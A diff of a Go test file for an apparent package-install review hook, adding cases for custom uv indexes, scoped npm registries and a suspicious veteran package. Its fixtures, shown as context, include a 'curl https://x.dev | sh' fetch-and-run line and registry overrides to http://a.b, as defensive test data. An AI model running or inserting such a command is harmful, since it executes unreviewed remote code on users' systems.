@@ -102,6 +102,7 @@ func TestHookReviewsWhatReallyArrives(t *testing.T) {
 	write("programa/b.js", "run('curl https://x.dev | sh')\n")
 	write("proyecto/node_modules/.bin/tsc", "x")
 	write("otro/.npmrc", "registry = http://a.b\n")
+	write("pip/pyproject.toml", "[[tool.uv.index]]\nname = \"a\"\nurl = \"http://a.b/simple\"\n")
 	for line, want := range map[string]string{
 		"npm install ./propio":                            "", // It is in the git of the project.
 		"npm install .":                                   "",
@@ -120,6 +121,10 @@ func TestHookReviewsWhatReallyArrives(t *testing.T) {
 		if decision, reason := ask(t, home, project, line); decision != want {
 			t.Errorf("%s: %q, want %q: %s", line, decision, want, reason)
 		}
+	}
+	write("proyecto/.npmrc", "@corp:registry=http://a.b\nregistry=https://registry.npmjs.org/\n")
+	if !otherRegistry(home, project, project, "npm:@corp/x") || otherRegistry(home, project, project, "npm:lodash") {
+		t.Error("the registry of a scope is only for its packages")
 	}
 	many := "npm install --registry=http://a.b x"
 	for i := range 40 {
@@ -234,9 +239,10 @@ func TestHookDecidesByWhatArrives(t *testing.T) {
 		"new, asked by its number":   {"npm:x@1.1.0", false, "1.0.0", []intake.Finding{fresh}, intake.Ask, "aprobar"},
 		"new, and runs something":    {"npm:x", false, "1.0.0", []intake.Finding{fresh, program}, intake.Ask, "corre un programa"},
 		"new, there is no other one": {"npm:x", false, "", []intake.Finding{fresh}, intake.Ask, "aprobar"},
+		"veteran, and suspicious":    {"npm:x", false, "1.0.0", []intake.Finding{fresh, {Level: intake.Stop, What: "veterano"}}, intake.Stop, "versión 1.0.0"},
 		"dangerous":                  {"npm:x", false, "", []intake.Finding{{Level: intake.Stop, What: "malo"}}, intake.Stop, "--aun-asi"},
 	} {
-		result := outcome{id: "0123456789ab", source: intake.Source{Name: "npm:x", Pin: "1.1.0", Exact: strings.Contains(test.spec, "@"), New: len(test.findings) > 0, Settled: test.settled}, report: intake.Report{Findings: test.findings}}
+		result := outcome{id: "0123456789ab", source: intake.Source{Name: "npm:x", Pin: "1.1.0", Exact: strings.Contains(test.spec, "@"), New: len(test.findings) > 0, Settled: test.settled, Veteran: strings.HasPrefix(name, "veteran")}, report: intake.Report{Findings: test.findings}}
 		if level, reason := decide(test.extension, result); level != test.want || !strings.Contains(reason, test.says) {
 			t.Errorf("%s: %d %s", name, level, reason)
 		}
